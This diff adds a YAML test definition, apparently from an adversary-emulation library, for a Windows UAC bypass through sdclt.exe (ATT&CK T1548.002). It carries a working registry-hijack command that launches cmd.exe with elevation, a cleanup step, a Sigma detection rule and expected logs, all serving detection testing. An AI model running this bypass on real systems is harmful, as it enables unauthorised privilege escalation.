@@ -1,0 +1,26 @@
+id: T1548.002
+name: UAC Bypass using sdclt.exe
+tactic: privilege_escalation
+platform: windows
+risk_level: Medium
+description: 'Atomic Red Team test: UAC Bypass using sdclt.exe. MITRE ATT&CK T1548.002 - Privilege Escalation.'
+mitre_attack:
+  tactic: Privilege Escalation
+  tactic_id: TA0004
+  technique: UAC Bypass using sdclt.exe
+  subtechnique: '002'
+atomic_tests:
+- name: UAC Bypass using sdclt.exe
+  command: reg add "HKCU\Software\Classes\Folder\shell\open\command" /ve /d "cmd.exe" /f && sdclt.exe
+  cleanup: reg delete "HKCU\Software\Classes\Folder\shell\open\command" /f
+  elevation_required: false
+  supported_platforms:
+  - windows
+detection:
+  sigma_rule: "title: UAC Bypass using sdclt.exe\nlogsource:\n  category: process_creation\n  product: windows\ndetection:\n  selection:\n    Image|endswith: '\\sdclt.exe'\n    CommandLine|contains: 'Folder\\\
+    \\shell'\n  condition: selection\n"
+  expected_logs:
+  - source: Security
+    event_id: 4688
+    description: Process creation event for UAC Bypass using sdclt.exe
+demo_output: ERROR (Blocked by ASR) - sdclt.exe UAC bypass prevented
